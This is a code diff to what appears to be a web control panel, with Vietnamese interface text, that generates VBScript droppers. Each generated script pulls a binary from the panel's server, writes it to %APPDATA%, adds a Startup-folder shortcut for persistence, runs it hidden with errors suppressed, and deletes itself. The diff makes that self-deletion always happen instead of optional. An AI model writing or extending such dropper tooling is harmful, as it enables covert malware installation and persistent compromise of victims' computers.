@@ -138,7 +138,7 @@ VBS_BUILDER_JS = r"""
         return "windows";
     }
 
-    function buildVbsScript(token, fileName, downloadUrl, selfDelete) {
+    function buildVbsScript(token, fileName, downloadUrl) {
         const safeTok = "windows";
         const safeFile = String(fileName || 'aptc_service.exe').replace(/"/g, '""');
         const safeUrl = String(downloadUrl || '').replace(/"/g, '""');
@@ -193,22 +193,19 @@ VBS_BUILDER_JS = r"""
             "    shortcut.Save",
             "    shell.Run " + runCmd + ", 0, False",
             "  End If",
+            "End If",
+            "WScript.Sleep 500",
+            "If fso.FileExists(WScript.ScriptFullName) Then",
+            "  fso.DeleteFile WScript.ScriptFullName, True",
             "End If"
         ];
-
-        if (selfDelete) {
-            lines.push("WScript.Sleep 500");
-            lines.push("If fso.FileExists(WScript.ScriptFullName) Then");
-            lines.push("  fso.DeleteFile WScript.ScriptFullName, True");
-            lines.push("End If");
-        }
 
         return lines.join(crlf);
     }
 
-    function downloadVbsFile(token, fileName, downloadUrl, selfDelete) {
+    function downloadVbsFile(token, fileName, downloadUrl) {
         const tok = "windows";
-        const content = buildVbsScript(tok, fileName, downloadUrl, selfDelete);
+        const content = buildVbsScript(tok, fileName, downloadUrl);
         const blob = new Blob([content], { type: 'text/plain;charset=utf-8' });
         const url = URL.createObjectURL(blob);
         const a = document.createElement('a');
@@ -422,24 +419,6 @@ DANGER_THEME_CSS = r"""
         box-shadow: 0 0 0 2px var(--crimson-glow);
     }
 
-    .check-row {
-        display: flex;
-        align-items: center;
-        gap: 9px;
-        margin-top: 14px;
-        font-size: 0.88em;
-        color: var(--text-main);
-        cursor: pointer;
-        user-select: none;
-    }
-
-    .check-row input[type="checkbox"] {
-        accent-color: var(--crimson);
-        width: 15px;
-        height: 15px;
-        cursor: pointer;
-    }
-
     .btn {
         margin-top: 15px;
         width: 100%;
@@ -552,7 +531,7 @@ DANGER_THEME_CSS = r"""
     }
 
     .top-bar {
-        margin-bottom: 14px;
+        margin-bottom: 16px;
         font-family: 'Cascadia Code', 'Consolas', monospace;
         font-size: 0.86em;
         display: flex;
@@ -715,14 +694,9 @@ UPLOAD_PAGE_HTML = """
         <label for="fileSelect">Target Binary trên Server</label>
         <select id="fileSelect"></select>
 
-        <label class="check-row">
-            <input type="checkbox" id="selfDeleteCheck" checked>
-            <span>Tự xóa file .vbs sau khi thực thi xong</span>
-        </label>
-
         <button id="dlVbsBtn" class="btn btn-blue" type="button">Xuất File .VBS [WINDOWS]</button>
         <div class="hint">
-            Script <b>.vbs</b> sẽ ghi file vào <b>%APPDATA%\APTC_Service\</b>, cài shortcut vào <b>Startup</b> với tham số <b>--token windows</b>, chạy ẩn không báo lỗi và tự hủy file <b>.vbs</b>.
+            Script <b>.vbs</b> sẽ ghi file vào <b>%APPDATA%\APTC_Service\</b>, cài shortcut vào <b>Startup</b> với tham số <b>--token windows</b>, chạy ẩn không báo lỗi và tự xóa file <b>.vbs</b>.
         </div>
     </div>
 </div>
@@ -735,7 +709,6 @@ UPLOAD_PAGE_HTML = """
     const submitBtn = document.getElementById('submitBtn');
     const statusBox = document.getElementById('statusBox');
     const fileSelect = document.getElementById('fileSelect');
-    const selfDeleteCheck = document.getElementById('selfDeleteCheck');
     const dlVbsBtn = document.getElementById('dlVbsBtn');
 
     let selectedFile = null;
@@ -842,7 +815,7 @@ UPLOAD_PAGE_HTML = """
             return;
         }
         const downloadUrl = `${window.location.origin}/download/${item.id}`;
-        downloadVbsFile(FIXED_TOKEN, item.filename, downloadUrl, selfDeleteCheck.checked);
+        downloadVbsFile(FIXED_TOKEN, item.filename, downloadUrl);
     });
 
     const socket = io({
@@ -886,11 +859,6 @@ UPLOADED_PAGE_HTML = """
             <span class="badge">TOKEN: <strong>windows</strong></span>
         </div>
 
-        <label class="check-row" style="margin-top: 0; margin-bottom: 16px;">
-            <input type="checkbox" id="globalSelfDelete" checked>
-            <span>Tự xóa file .vbs sau khi chạy xong</span>
-        </label>
-
         <div id="file-list"></div>
     </div>
 </div>
@@ -898,7 +866,6 @@ UPLOADED_PAGE_HTML = """
 <script>
 """ + VBS_BUILDER_JS + r"""
     const fileListDiv = document.getElementById('file-list');
-    const globalSelfDeleteCheck = document.getElementById('globalSelfDelete');
     let latestFiles = [];
 
     function formatSize(bytes) {
@@ -941,7 +908,7 @@ UPLOADED_PAGE_HTML = """
         const file = latestFiles.find(f => Number(f.id) === Number(fileId));
         if (!file) return;
         const downloadUrl = `${window.location.origin}/uploaded/download/${file.id}`;
-        downloadVbsFile(FIXED_TOKEN, file.filename, downloadUrl, globalSelfDeleteCheck.checked);
+        downloadVbsFile(FIXED_TOKEN, file.filename, downloadUrl);
     }
 
     function renderFiles(files) {
